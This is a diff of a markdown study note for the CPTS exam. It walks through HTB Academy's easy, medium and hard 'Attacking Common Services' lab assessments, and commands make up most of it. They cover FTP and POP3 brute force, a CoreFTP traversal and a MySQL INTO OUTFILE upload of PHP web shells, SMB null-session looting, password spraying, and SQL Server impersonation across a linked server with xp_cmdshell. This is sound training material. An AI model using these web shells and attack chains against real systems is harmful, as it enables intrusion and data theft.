@@ -1,109 +1,264 @@
-### Summary and Key Takeaways
+---
+tags:
+  - cpts
+  - common-services
+  - skills-assessment
+  - ftp
+  - smtp
+  - dns
+  - sql-server
+  - smb
+date: "2026-08-14"
+status: complete
+difficulty: mixed
+---
 
-The Hard Difficulty Skills Assessment involves a complex series of steps that require advanced knowledge of Windows services, SQL Server exploitation, and cross-server attacks. Below is a detailed breakdown of each phase and the key takeaways from this assessment.
+# 🎯 Skills Assessment - Attacking Common Services
 
-#### Phase 1: Service Discovery
-- **Tools Used**: Nmap
-- **Actions**:
-  - Conducted an aggressive scan (`-A`) to identify open ports and services.
-  - Identified critical services such as SMB, SQL Server, RDP, and RPC.
-- **Key Services**:
-  - `SMB (445)`: Remote file access and command execution.
-  - `SQL Server (1433)`: Database management system with potential for privilege escalation.
-  - `RDP (3389)`: Terminal services for remote desktop access.
-  - `RPC (135)`: Common Windows service used for inter-process communication.
+> [!ABSTRACT] Overview
+> This document covers the complete **Skills Assessment Trilogy (Easy, Medium, Hard)** from HTB Academy's "Attacking Common Services" module. These practical exercises demonstrate **comprehensive attack chains** combining multiple service exploitation techniques, from basic web/FTP abuse to advanced Windows SQL Server linked server exploitation.
 
-#### Phase 2: SMB Share Enumeration & File Collection
-- **Tools Used**: smbclient, CrackMapExec
-- **Actions**:
-  - Enumerated SMB shares and discovered the `Home` share available for anonymous access.
-  - Explored the `Home` directory to find department-specific directories (`HR`, `IT`, `OPS`, `Projects`).
-  - Collected files from the `IT` department, including `creds.txt`, `random.txt`, `information.txt`, `notes.txt`, and `secrets.txt`.
-- **Key Discovery**:
-  - Found potential passwords in `creds.txt` and `secrets.txt`.
+---
 
-#### Phase 3: Custom Wordlist Creation & Credential Attacks
-- **Tools Used**: CrackMapExec, smbclient
-- **Actions**:
-  - Created a custom wordlist by combining the contents of collected files.
-  - Conducted a brute-force attack using CrackMapExec to find valid credentials for user `fiona`.
-- **Key Discovery**:
-  - Valid credentials: `fiona:48Ns72!bns74@S84NNNSl`.
+# 🟢 Skills Assessment - Easy Difficulty
 
-#### Phase 4: RDP Authentication & SQL Server Access
-- **Tools Used**: xfreerdp, SQLCMD
-- **Actions**:
-  - Connected to the target machine using RDP with the discovered credentials.
-  - Accessed the local SQL Server instance using Windows Authentication.
-- **Key Discovery**:
-  - Established a connection to the SQL Server and confirmed access.
+> [!INFO] Objective & Scope
+> **Target Domain:** `inlanefreight.htb`
+> **Objective:** Assess the target server and obtain the contents of the `flag.txt` file.
+> **Skills Tested:** Service enumeration, SMTP user enumeration, FTP credential attacks, CoreFTP directory traversal, MySQL file write.
 
-#### Phase 5: SQL Server User Impersonation Discovery
-- **Tools Used**: T-SQL queries
-- **Actions**:
-  - Enumerated users who can be impersonated by checking `sys.server_permissions`.
-- **Key Discovery**:
-  - Found that user `john` has the `IMPERSONATE` permission.
+## 🔍 Phase 1 & 2: Service Discovery & User Enumeration
 
-#### Phase 6: Linked Server Discovery & Exploitation
-- **Tools Used**: T-SQL queries, SQLCMD
-- **Actions**:
-  - Enumerated linked servers and discovered a remote server (`LOCAL.TEST.LINKED.SRV`) that user `john` can access.
-  - Impersonated the `john` user to check privileges on the linked server.
-- **Key Discovery**:
-  - User `john` has `sysadmin` privileges on the linked server.
+> [!EXAMPLE] Initial Nmap Scan & SMTP Enumeration
+> ```bash
+> # Key Services Identified: FTP (21), SMTP (25), HTTP (80), HTTPS (443), MySQL (3306)
+> nmap -A 10.129.203.7
+> 
+> # Download user list and enumerate via SMTP RCPT TO
+> wget https://academy.hackthebox.com/storage/resources/users.zip && unzip users.zip
+> smtp-user-enum -M RCPT -U users.list -D inlanefreight.htb -t 10.129.203.7
+> ```
+> **Discovery:** Valid user `fiona@inlanefreight.htb` discovered.
 
-#### Phase 7: xp_cmdshell Enablement & Command Execution
-- **Tools Used**: T-SQL queries, SQLCMD
-- **Actions**:
-  - Enabled `xp_cmdshell` on the remote server to execute commands.
-  - Executed a command to retrieve the administrator flag from the remote system.
-- **Key Discovery**:
-  - Successfully retrieved the HTB flag using xp_cmdshell.
+## 🔐 Phase 3 & 4: FTP Brute Force & Intelligence Gathering
 
-### Key Takeaways
+> [!EXAMPLE] FTP Credential Attack
+> ```bash
+> # CRITICAL: Use -t 1 to avoid 550 connection errors on CoreFTP
+> hydra -l fiona -P /usr/share/wordlists/rockyou.txt ftp://10.129.203.7 -u -t 1
+> ```
+> **Result:** Valid credentials `fiona:987654321` discovered.
 
-1. **Service Enumeration**: Understanding and leveraging multiple services (SMB, SQL Server, RDP) for different stages of an attack is crucial.
-2. **Credential Attacks**: Combining collected data to create custom wordlists can significantly improve the success rate of brute-force attacks.
-3. **Windows Authentication**: Exploiting Windows authentication mechanisms to gain access to critical systems and services.
-4. **SQL Server Impersonation**: Leveraging SQL Server impersonation privileges for privilege escalation across linked servers.
-5. **Cross-Server Attacks**: Developing complex attack chains that involve multiple stages of exploitation, including cross-server command execution.
+> [!EXAMPLE] FTP Intelligence Gathering
+> ```bash
+> ftp 10.129.203.7
+> # Login with fiona:987654321
+> ftp> get WebServersInfo.txt
+> ```
+> **Key Intel from `WebServersInfo.txt`:**
+> - **CoreFTP:** Directory `C:\CoreFTP`, Ports 21 & 443.
+> - **Apache:** Directory `C:\xampp\htdocs\`, Ports 80 & 4443.
 
-### Complete Attack Chain Summary
+## 🚀 Phase 5 & 6: Exploitation (Web Shell Deployment)
 
-1. **Service Discovery** → Nmap scan
-2. **SMB Share Enumeration** → smbclient
-3. **File Collection** → smbclient
-4. **Wordlist Creation** → cat files > passwords.txt
-5. **Credential Attacks** → CrackMapExec
-6. **RDP Authentication** → xfreerdp
-7. **SQL Server Access** → SQLCMD
-8. **Impersonation Discovery** → T-SQL queries
-9. **Linked Server Discovery** → T-SQL queries
-10. **User Impersonation** → EXECUTE AS LOGIN
-11. **Linked Server Access** → EXECUTE AT [LINKED.SERVER]
-12. **xp_cmdshell Enablement** → EXECUTE sp_configure
-13. **Administrator Flag Extraction** → xp_cmdshell
+> [!ATTENTION] Method 1: CoreFTP Directory Traversal (CVE-2022-22836)
+> CoreFTP Server build 725 allows directory traversal via an HTTP PUT request.
+> ```bash
+> # Upload web shell to Apache web root via HTTPS traversal
+> curl -k -X PUT -H "Host: 10.129.203.7" --basic -u fiona:987654321 \
+>   --data-binary '<?php echo shell_exec($_GET["c"]);?>' \
+>   --path-as-is https://10.129.203.7/../../../../../../xampp/htdocs/shell.php
+> ```
 
-### Skills Matrix
+> [!ATTENTION] Method 2: MySQL File Write (`INTO OUTFILE`)
+> ```bash
+> mysql -u fiona -p987654321 -h 10.129.203.7
+> ```
+> ```sql
+> -- Check if file write is allowed (Empty = Allowed)
+> show variables like "secure_file_priv";
+> 
+> -- Write web shell directly to Apache root
+> SELECT "<?php echo shell_exec($_GET['c']);?>" INTO OUTFILE 'C:/xampp/htdocs/shell.php';
+> ```
 
-#### Foundation Level (Easy)
-- Multi-service enumeration and exploitation
-- Web application attack vectors
-- Database exploitation techniques
-- Alternative exploitation path discovery
+## 🎯 Phase 7: Flag Extraction
 
-#### Intermediate Level (Medium)
-- DNS infrastructure attacks
-- Internal network service discovery
-- Email-based intelligence gathering
-- SSH key-based authentication
+> [!SUCCESS] Web Shell Execution
+> ```bash
+> curl -w "\n" "http://10.129.203.7/shell.php?c=type%20C:\\users\\administrator\\desktop\\flag.txt"
+> ```
+> **✅ Flag Obtained:** `HTB{...}`
 
-#### Advanced Level (Hard)
-- Windows enterprise environment exploitation
-- SMB share and file system analysis
-- SQL Server authentication and impersonation
-- Cross-server attack chain development
-- Administrative privilege escalation
+---
 
-This comprehensive assessment provides a thorough understanding of advanced penetration testing techniques, making it an excellent preparation tool for the CPTS exam.
+# 🟡 Skills Assessment - Medium Difficulty
+
+> [!INFO] Objective & Scope
+> **Target Domain:** `inlanefreight.htb`
+> **Objective:** Assess the target server and find the `flag.txt` file.
+> **Skills Tested:** DNS zone transfers, vHost enumeration, anonymous FTP, POP3 brute force, SSH key extraction.
+
+## 🔍 Phase 1 & 2: DNS Zone Transfer & vHost Discovery
+
+> [!EXAMPLE] DNS AXFR & Internal Service Discovery
+> ```bash
+> # DNS Zone Transfer
+> dig AXFR inlanefreight.htb @10.129.183.208
+> ```
+> **Discovery:** `int-ftp.inlanefreight.htb` points to `127.0.0.1`.
+> ```bash
+> # Add to /etc/hosts to route traffic to the target IP
+> sudo sh -c 'echo "10.129.183.208 int-ftp.inlanefreight.htb" >> /etc/hosts'
+> 
+> # Scan the internal vHost
+> nmap -p- -T4 -A int-ftp.inlanefreight.htb
+> ```
+> **Discovery:** ProFTPD server running on non-standard port **30021**.
+
+## 📂 Phase 3 & 4: Anonymous FTP & POP3 Brute Force
+
+> [!EXAMPLE] Anonymous FTP & POP3 Attack
+> ```bash
+> # Connect to internal FTP
+> ftp int-ftp.inlanefreight.htb 30021
+> # User: anonymous | Pass: test@test.com
+> ftp> cd simon
+> ftp> get mynotes.txt
+> ```
+> **Intel:** `mynotes.txt` contains a custom password list for user `simon`.
+> ```bash
+> # Brute force POP3 (Port 110) with the custom list
+> hydra -l simon -P mynotes.txt pop3://10.129.183.208
+> ```
+> **Result:** Valid credentials `simon:8Ns8j1b!23hs4921smHzwn`.
+
+## 📧 Phase 5 & 6: POP3 Email Access & SSH Key Extraction
+
+> [!EXAMPLE] Manual POP3 Interaction
+> ```bash
+> nc -nv 10.129.183.208 110
+> user simon
+> pass 8Ns8j1b!23hs4921smHzwn
+> list
+> retr 1
+> ```
+> **Discovery:** Email contains an **OpenSSH Private Key** for `simon`.
+
+> [!EXAMPLE] SSH Key Formatting & Login
+> The key from the email has spaces instead of newlines. Fix it using `sed`:
+> ```bash
+> echo '-----BEGIN OPENSSH PRIVATE KEY----- b3BlbnNzaC1rZXktdjE... -----END OPENSSH PRIVATE KEY-----' | sed 's/ /\n/g' > id_rsa
+> chmod 600 id_rsa
+> 
+> # SSH into the target
+> ssh -i id_rsa simon@10.129.183.208
+> ```
+
+## 🎯 Phase 7: Flag Extraction
+
+> [!SUCCESS] Final Flag Retrieval
+> ```bash
+> simon@lin-medium:~$ cat flag.txt
+> ```
+> **✅ Flag Obtained:** `HTB{...}`
+
+---
+
+# 🔴 Skills Assessment - Hard Difficulty
+
+> [!INFO] Objective & Scope
+> **Target Domain:** Windows environment (`WIN-HARD`)
+> **Objective:** Retrieve user files and obtain the administrator flag.
+> **Skills Tested:** SMB enumeration, custom wordlist attacks, RDP authentication, SQL Server impersonation, Linked Server exploitation, `xp_cmdshell`.
+
+## 📂 Phase 1 & 2: SMB Enumeration & File Collection
+
+> [!EXAMPLE] SMB Null Session & File Download
+> ```bash
+> # List shares anonymously
+> smbclient -N -L 10.129.112.104
+> 
+> # Access the 'Home' share
+> smbclient -N //10.129.112.104/Home
+> smb: \> cd IT\Fiona\
+> smb: \IT\Fiona\> get creds.txt
+> smb: \IT\Simon\> get random.txt
+> smb: \IT\John\> mget *
+> ```
+> **Intel:** Downloaded `creds.txt`, `random.txt`, `information.txt`, `notes.txt`, `secrets.txt`.
+
+## 🔐 Phase 3 & 4: Custom Wordlist & RDP Access
+
+> [!EXAMPLE] CrackMapExec SMB Spraying
+> ```bash
+> # Combine all downloaded text files into a custom wordlist
+> cat creds.txt secrets.txt random.txt information.txt notes.txt > passwords.txt
+> 
+> # Spray against known users (fiona, simon, john)
+> sudo cme smb 10.129.112.104 -u fiona -p passwords.txt
+> ```
+> **Result:** Valid credentials `fiona:48Ns72!bns74@S84NNNSl`.
+
+> [!EXAMPLE] RDP Access
+> ```bash
+> xfreerdp /v:10.129.112.104 /u:fiona /p:'48Ns72!bns74@S84NNNSl' /cert-ignore
+> ```
+
+## 🗄️ Phase 5 & 6: SQL Server Impersonation & Linked Servers
+
+> [!EXAMPLE] SQLCMD & Impersonation Discovery
+> Open PowerShell on the RDP session and connect to the local SQL Server:
+> ```powershell
+> SQLCMD.EXE -S WIN-HARD
+> ```
+> ```sql
+> -- Find users we can impersonate
+> SELECT distinct b.name FROM sys.server_permissions a 
+> INNER JOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id 
+> WHERE a.permission_name = 'IMPERSONATE';
+> -- Result: john, simon
+> 
+> -- Find Linked Servers
+> SELECT srvname, isremote FROM sysservers;
+> -- Result: LOCAL.TEST.LINKED.SRV
+> ```
+
+> [!EXAMPLE] Linked Server Exploitation
+> ```sql
+> -- Impersonate 'john' and check privileges on the linked server
+> EXECUTE AS LOGIN = 'john';
+> EXECUTE('select @@servername, system_user, is_srvrolemember(''sysadmin'')') AT [LOCAL.TEST.LINKED.SRV];
+> -- Result: testadmin, 1 (Sysadmin on the linked server!)
+> ```
+
+## 💻 Phase 7: xp_cmdshell & Flag Extraction
+
+> [!EXAMPLE] Enable xp_cmdshell on Linked Server
+> ```sql
+> EXECUTE('EXECUTE sp_configure ''show advanced options'', 1; RECONFIGURE; EXECUTE sp_configure ''xp_cmdshell'', 1; RECONFIGURE') AT [LOCAL.TEST.LINKED.SRV];
+> ```
+
+> [!SUCCESS] Remote Command Execution
+> ```sql
+> -- Read the flag from the linked server's Administrator desktop
+> EXECUTE('xp_cmdshell ''type c:\users\administrator\desktop\flag.txt''') AT [LOCAL.TEST.LINKED.SRV];
+> ```
+> **✅ Flag Obtained:** `HTB{...}`
+
+---
+
+## 📊 Complete Skills Assessment Comparison
+
+> [!CHECK] Difficulty Progression & Skills Matrix
+> | **Level** | **Attack Chain Length** | **Key Services** | **Core Techniques** |
+> |---|---|---|---|
+> | **Easy** | 7 Phases | FTP, SMTP, HTTP, MySQL | SMTP Enum, FTP Brute Force, Dir Traversal, MySQL `INTO OUTFILE` |
+> | **Medium** | 10 Phases | DNS, FTP, POP3, SSH | DNS AXFR, vHost Routing, POP3 Brute Force, SSH Key Extraction |
+> | **Hard** | 13 Phases | SMB, RDP, SQL Server | SMB Null Session, Custom Wordlists, SQL Impersonation, Linked Servers |
+
+> [!TLDR] Key Takeaways for CPTS Exam
+> 1. **Intelligence is King:** Always read files found on FTP/SMB shares. They often contain passwords, directory paths, or SSH keys required for the next phase.
+> 2. **Think Outside the Standard Ports:** Internal services might be hidden behind vHosts (DNS AXFR) or running on non-standard ports (e.g., FTP on 30021).
+> 3. **Database Chaining:** MySQL `secure_file_priv` can lead to instant RCE via web shells. SQL Server Linked Servers combined with `IMPERSONATE` and `xp_cmdshell` are a classic path to Domain/Server Admin.
+> 4. **Tool Limitations:** Be aware of tool quirks (e.g., Hydra needing `-t 1` for CoreFTP, or SSH keys needing newline formatting via `sed`).
